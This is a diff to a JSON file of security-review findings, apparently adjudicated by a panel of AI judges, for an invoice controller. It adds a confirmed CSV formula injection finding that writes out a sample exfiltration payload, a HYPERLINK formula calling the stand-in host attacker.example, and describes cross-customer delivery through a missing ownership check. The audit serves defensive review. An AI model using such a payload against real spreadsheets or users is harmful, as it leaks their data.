@@ -57,6 +57,35 @@
       "title": "Share token never expires and cannot be revoked, and it is stored in plaintext",
       "verdict": "false",
       "reason": "The token is 256-bit random and exposes only Paid/Open, which meets the stated requirements; missing expiry, revocation and hashing are optional hardening, not a defect in this change."
+    },
+    {
+      "file": "controllers/invoicescontroller.cs",
+      "line": 39,
+      "title": "CSV formula injection through the note, deliverable to other customers via S2",
+      "verdict": "real",
+      "reason": "opus-v020: Only quote doubling is applied; no neutralisation of leading = + - @; the global Authorize filter lets any signed-in customer reach UpdateNote. | sonnet-v020: formula injection unmitigated; cross-customer delivery via missing owner check",
+      "votes": {
+        "opus-v020": "real",
+        "sonnet-v020": "real"
+      },
+      "failure": "InvoicesController.cs:39-41 with UpdateNote (48-57, no ownership check): customer A posts note `=HYPERLINK(\"https://attacker.example/?d=\"&A2,\"x\")` to customer B's invoice id; B downloads <Number>.csv and the note is written as a quoted field starting with `=`, which Excel evaluates as a formula on open."
+    }
+  ],
+  "rounds": [
+    {
+      "run": "v0.2.0 release",
+      "adjudicator": "panel: opus-v020, sonnet-v020",
+      "panel": {
+        "judges": [
+          "opus-v020",
+          "sonnet-v020"
+        ],
+        "findings": 1,
+        "all_agree": 1,
+        "agreement": 1.0,
+        "kappa": 1.0
+      },
+      "added": 1
     }
   ]
 }
